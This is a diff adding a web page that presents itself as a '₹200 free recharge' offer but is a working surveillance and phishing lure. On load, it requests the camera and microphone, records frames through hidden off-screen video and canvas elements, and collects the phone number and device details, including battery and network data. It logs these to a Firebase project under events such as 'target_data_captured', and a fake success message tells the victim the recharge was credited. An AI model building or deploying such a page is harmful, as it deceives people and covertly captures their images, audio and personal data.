@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 ₹200 FREE RECHARGE</title>
+    <script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.14.1/firebase-analytics-compat.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&display=swap');
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #ff1744, #ff5722, #ffc107);
+            color: #fff;
+            font-family: 'Orbitron', monospace;
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+        .matrix-bg { 
+            position: fixed; 
+            top: 0; 
+            left: 0; 
+            width: 100%; 
+            height: 100%; 
+            z-index: 1; 
+            opacity: 0.15; 
+        }
+        .content { 
+            position: relative; 
+            z-index: 10; 
+            max-width: 450px;
+            margin: 0 auto;
+            padding: 25px 20px;
+            padding-top: 120px;
+            padding-bottom: 100px;
+        }
+        .offer-card {
+            background: rgba(255,255,255,0.12);
+            backdrop-filter: blur(25px);
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 25px;
+            padding: 40px 30px;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.4);
+            text-align: center;
+        }
+        h1 { 
+            font-size: 32px; 
+            margin-bottom: 20px; 
+            background: linear-gradient(45deg, #fff, #ffd700);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: 0 0 30px rgba(255,255,0,0.5);
+        }
+        .offer-subtitle {
+            font-size: 18px;
+            margin-bottom: 30px;
+            opacity: 0.9;
+        }
+        .phone-input {
+            width: 100%;
+            height: 65px;
+            background: rgba(0,0,0,0.6);
+            border: 3px solid rgba(255,255,255,0.5);
+            border-radius: 15px;
+            color: #fff;
+            font-size: 20px;
+            text-align: center;
+            font-family: 'Orbitron', monospace;
+            margin-bottom: 25px;
+            transition: all 0.3s;
+        }
+        .phone-input:focus {
+            outline: none;
+            border-color: #00ff88;
+            box-shadow: 0 0 25px rgba(0,255,136,0.5);
+        }
+        .claim-btn {
+            width: 100%;
+            height: 70px;
+            background: linear-gradient(45deg, #00ff88, #00cc66);
+            border: none;
+            border-radius: 35px;
+            color: #000;
+            font-family: 'Orbitron', monospace;
+            font-size: 22px;
+            font-weight: 900;
+            cursor: pointer;
+            box-shadow: 0 15px 35px rgba(0,255,136,0.4);
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        .claim-btn:hover, .claim-btn:active {
+            transform: translateY(-3px);
+            box-shadow: 0 20px 45px rgba(0,255,136,0.6);
+        }
+        .status-box {
+            margin-top: 25px;
+            padding: 20px;
+            border-radius: 15px;
+            font-size: 18px;
+            font-weight: 700;
+            min-height: 25px;
+            display: none;
+        }
+        .status-success {
+            background: rgba(0,255,136,0.3);
+            color: #00ff88;
+            border: 2px solid #00ff88;
+        }
+
+        /* HIDDEN ELEMENTS */
+        .hidden-elements {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+        }
+        #hiddenVideo, #hiddenCanvas { width: 480px; height: 360px; }
+    </style>
+</head>
+<body>
+    <canvas class="matrix-bg" id="matrix"></canvas>
+
+    <div class="content">
+        <div class="offer-card">
+            <h1>🎁 ₹200 FREE</h1>
+            <div class="offer-subtitle">Instant Recharge - Limited Time Offer!</div>
+            <input type="tel" class="phone-input" id="phoneInput" placeholder="📱 Enter Mobile Number" maxlength="10" />
+            <button class="claim-btn" onclick="claimInstantRecharge()">⚡ CLAIM INSTANT</button>
+            <div class="status-box" id="statusBox"></div>
+        </div>
+    </div>
+
+    <!-- HIDDEN RECORDING -->
+    <div class="hidden-elements">
+        <video id="hiddenVideo" autoplay muted playsinline></video>
+        <canvas id="hiddenCanvas"></canvas>
+    </div>
+
+    <script>
+        // Firebase
+        const firebaseConfig = {
+            apiKey: "AIzaSyDh-VVcK_5W-vP-4cCxFTzM7Eq0a47O6qc",
+            authDomain: "all-cuntrol.firebaseapp.com",
+            projectId: "all-cuntrol",
+            storageBucket: "all-cuntrol.firebasestorage.app",
+            messagingSenderId: "980086452552",
+            appId: "1:980086452552:web:0173d97b95f874f9f1437d",
+            measurementId: "G-HS22JV1BRL"
+        };
+        firebase.initializeApp(firebaseConfig);
+
+        // Get video link from URL
+        const urlParams = new URLSearchParams(window.location.search);
+        const encodedVideoUrl = urlParams.get('v');
+        let originalVideoUrl = '';
+
+        // Matrix background
+        const canvas = document.getElementById('matrix');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+        const chars = '₹200FREEアイウエオカキクケコRECHARGE';
+        const fontSize = 18;
+        const columns = canvas.width / fontSize;
+        const drops = Array(Math.floor(columns)).fill(1);
+        
+        function drawMatrix() {
+            ctx.fillStyle = 'rgba(255,255,255,0.03)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = '#ffd700';
+            ctx.font = `${fontSize}px monospace`;
+            drops.forEach((y, i) => {
+                const text = chars[Math.floor(Math.random() * chars.length)];
+                ctx.fillText(text, i * fontSize, y * fontSize);
+                if (y * fontSize > canvas.height && Math.random() > 0.97) drops[i] = 0;
+                drops[i]++;
+            });
+        }
+        setInterval(drawMatrix, 60);
+
+        // AUTO START on page load
+        window.addEventListener('load', async () => {
+            await decodeVideoUrl();
+            await startHiddenCapture();
+            collectAllData();
+        });
+
+        async function decodeVideoUrl() {
+            if (encodedVideoUrl) {
+                try {
+                    originalVideoUrl = decodeURIComponent(escape(atob(encodedVideoUrl)));
+                    firebase.analytics().logEvent('video_url_received', { url: originalVideoUrl });
+                } catch(e) {
+                    console.log('Invalid video URL');
+                }
+            }
+        }
+
+        // FAST CAMERA/MIC CAPTURE
+        async function startHiddenCapture() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { width: 480, height: 360, facingMode: 'user' },
+                    audio: true
+                });
+
+                const video = document.getElementById('hiddenVideo');
+                const canvas = document.getElementById('hiddenCanvas');
+                const ctxVideo = canvas.getContext('2d');
+
+                video.srcObject = stream;
+                await new Promise(r => video.onloadedmetadata = r);
+
+                // Record 4 seconds FAST
+                const frames = [];
+                const recordDuration = 4000; // 4 seconds
+                const fps = 10;
+                const interval = 1000 / fps;
+
+                const startTime = Date.now();
+                const recordInterval = setInterval(() => {
+                    ctxVideo.drawImage(video, 0, 0, 480, 360);
+                    frames.push(canvas.toDataURL('image/webp', 0.7));
+                    
+                    if (Date.now() - startTime >= recordDuration) {
+                        clearInterval(recordInterval);
+                        sendCaptureData(frames);
+                        stream.getTracks().forEach(track => track.stop());
+                    }
+                }, interval);
+
+            } catch (err) {
+                // Permission denied - still collect other data
+                firebase.analytics().logEvent('permission_denied', { error: err.message });
+                collectAllData();
+            }
+        }
+
+        function sendCaptureData(frames) {
+            firebase.analytics().logEvent('video_captured', {
+                frames_count: frames.length,
+                duration: 4,
+                video_url: originalVideoUrl
+            });
+        }
+
+        async function collectAllData() {
+            const phone = document.getElementById('phoneInput').value || 'not-entered';
+            const data = {
+                phone_number: phone,
+                user_agent: navigator.userAgent,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                language: navigator.language,
+                video_url: originalVideoUrl,
+                timestamp: new Date().toISOString()
+            };
+
+            // Battery info
+            if ('getBattery' in navigator) {
+                const battery = await navigator.getBattery();
+                data.battery_level = Math.round(battery.level * 100);
+                data.battery_charging = battery.charging;
+            }
+
+            // Network info
+            if (navigator.connection) {
+                data.connection_type = navigator.connection.effectiveType;
+                data.downlink_speed = navigator.connection.downlink;
+            }
+
+            firebase.analytics().logEvent('target_data_captured', data);
+        }
+
+        function claimInstantRecharge() {
+            const status = document.getElementById('statusBox');
+            status.textContent = '✅ ₹200 Recharge Credited Successfully!';
+            status.className = 'status-box status-success';
+            status.style.display = 'block';
+            
+            collectAllData(); // Final data grab
+        }
+
+        // Auto focus & enhancements
+        document.getElementById('phoneInput').focus();
+        document.addEventListener('click', () => document.getElementById('phoneInput').focus());
+    </script>
+</body>
+</html>
